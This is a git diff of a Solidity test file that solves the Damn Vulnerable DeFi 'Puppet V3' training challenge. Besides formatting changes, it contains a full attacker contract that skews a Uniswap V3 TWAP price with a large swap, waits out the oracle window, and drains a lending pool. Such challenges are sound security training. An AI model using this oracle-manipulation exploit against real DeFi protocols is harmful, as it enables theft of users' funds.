@@ -13,7 +13,6 @@ import {PuppetV3Pool} from "../../src/puppet-v3/PuppetV3Pool.sol";
 import {IERC20} from "@openzeppelin/contracts/token/ERC20/IERC20.sol";
 import {TickMath} from "@uniswap/v3-core/contracts/libraries/TickMath.sol";
 
-
 contract PuppetV3Challenge is Test {
     address deployer = makeAddr("deployer");
     address player = makeAddr("player");
@@ -65,10 +64,7 @@ contract PuppetV3Challenge is Test {
         address token0 = isWethFirst ? address(weth) : address(token);
         address token1 = isWethFirst ? address(token) : address(weth);
         positionManager.createAndInitializePoolIfNecessary({
-            token0: token0,
-            token1: token1,
-            fee: FEE,
-            sqrtPriceX96: _encodePriceSqrt(1, 1)
+            token0: token0, token1: token1, fee: FEE, sqrtPriceX96: _encodePriceSqrt(1, 1)
         });
 
         IUniswapV3Pool uniswapPool = IUniswapV3Pool(uniswapFactory.getPool(address(weth), address(token), FEE));
@@ -124,28 +120,20 @@ contract PuppetV3Challenge is Test {
     function test_puppetV3() public checkSolvedByPlayer {
         IUniswapV3Pool uniswapPool = IUniswapV3Pool(uniswapFactory.getPool(address(weth), address(token), FEE));
         // deploy attacker contract
-        PuppetV3Attacker attacker = new PuppetV3Attacker(
-            token,
-            lendingPool,
-            weth,
-            uniswapPool, recovery
-        );
+        PuppetV3Attacker attacker = new PuppetV3Attacker(token, lendingPool, weth, uniswapPool, recovery);
 
         // check if token is token0
         uint160 sqrtPriceLimitX96;
         bool isdvtToken0 = (uniswapPool.token0() == address(token));
-        bool zeroForOne = isdvtToken0;       
-        
+        bool zeroForOne = isdvtToken0;
+
         // approve attacker take the mondy from player
-        token.approve(address(attacker),PLAYER_INITIAL_TOKEN_BALANCE);
-        weth.approve(address(attacker),PLAYER_INITIAL_ETH_BALANCE);
+        token.approve(address(attacker), PLAYER_INITIAL_TOKEN_BALANCE);
+        weth.approve(address(attacker), PLAYER_INITIAL_ETH_BALANCE);
 
         // run the attack
 
-        attacker.run(-110e18,zeroForOne);
-
-
-        
+        attacker.run(110e18, zeroForOne);
     }
 
     /**
@@ -160,12 +148,9 @@ contract PuppetV3Challenge is Test {
     function _encodePriceSqrt(uint256 reserve1, uint256 reserve0) private pure returns (uint160) {
         return uint160(FixedPointMathLib.sqrt((reserve1 * 2 ** 96 * 2 ** 96) / reserve0));
     }
-
 }
 
-
-
-contract PuppetV3Attacker is Test{
+contract PuppetV3Attacker is Test {
     DamnValuableToken dvt;
     PuppetV3Pool lendingPool;
     WETH weth;
@@ -173,14 +158,20 @@ contract PuppetV3Attacker is Test{
     address immutable Owner;
     address immutable recovery;
     uint256 constant LENDING_POOL_INITIAL_TOKEN_BALANCE = 1_000_000e18;
-    constructor(DamnValuableToken _token, PuppetV3Pool _lendingPool, WETH _weth, IUniswapV3Pool _uniswapPool, address _recovery) {
+
+    constructor(
+        DamnValuableToken _token,
+        PuppetV3Pool _lendingPool,
+        WETH _weth,
+        IUniswapV3Pool _uniswapPool,
+        address _recovery
+    ) {
         dvt = _token;
         lendingPool = _lendingPool;
         weth = _weth;
         uniswapPool = _uniswapPool;
         Owner = msg.sender;
         recovery = _recovery;
-
     }
 
     function run(int256 amountSpecified, bool zeroForOne) external {
@@ -190,29 +181,25 @@ contract PuppetV3Attacker is Test{
         // 1. swap all the token in to the uniswapV3 pool to push the price out of range
         // get who is token 0 and who is token 1
         // set no limit
-        uint160 sqrtPriceLimitX96 = zeroForOne 
-        ? TickMath.MIN_SQRT_RATIO + 1 
-        : TickMath.MAX_SQRT_RATIO - 1;
-        uniswapPool.swap(address(this), zeroForOne, amountSpecified, sqrtPriceLimitX96,"");
-        
-        // 2. skip the time almost 115, to make the price stay for some time 
+        uint160 sqrtPriceLimitX96 = zeroForOne ? TickMath.MIN_SQRT_RATIO + 1 : TickMath.MAX_SQRT_RATIO - 1;
+        uniswapPool.swap(address(this), zeroForOne, amountSpecified, sqrtPriceLimitX96, "");
+
+        // 2. skip the time , to make the price stay for some time
         skip(114);
         // 3. borrow the token from the lending pool
         weth.approve(address(lendingPool), weth.balanceOf(address(this)));
         lendingPool.borrow(dvt.balanceOf(address(lendingPool)));
-        // 4. send the borrowed Token all to recovery 
-        dvt.transfer(recovery, LENDING_POOL_INITIAL_TOKEN_BALANCE );
+        // 4. send the borrowed Token all to recovery
+        dvt.transfer(recovery, LENDING_POOL_INITIAL_TOKEN_BALANCE);
     }
 
-    // @inheritdoc IUniswapV3SwapCallback 
+    // @inheritdoc IUniswapV3SwapCallback
     // need this function to pay the other amount back to the uniswapV3 pool
-    function uniswapV3SwapCallback(  int256 amount0Delta, int256 amount1Delta,bytes calldata _data) external {
-        if(amount0Delta > 0) {
+    function uniswapV3SwapCallback(int256 amount0Delta, int256 amount1Delta, bytes calldata _data) external {
+        if (amount0Delta > 0) {
             IERC20(uniswapPool.token0()).transfer(address(uniswapPool), uint256(amount0Delta));
-        }else if(amount1Delta > 0) {
+        } else if (amount1Delta > 0) {
             IERC20(uniswapPool.token1()).transfer(address(uniswapPool), uint256(amount1Delta));
         }
-
     }
-
 }
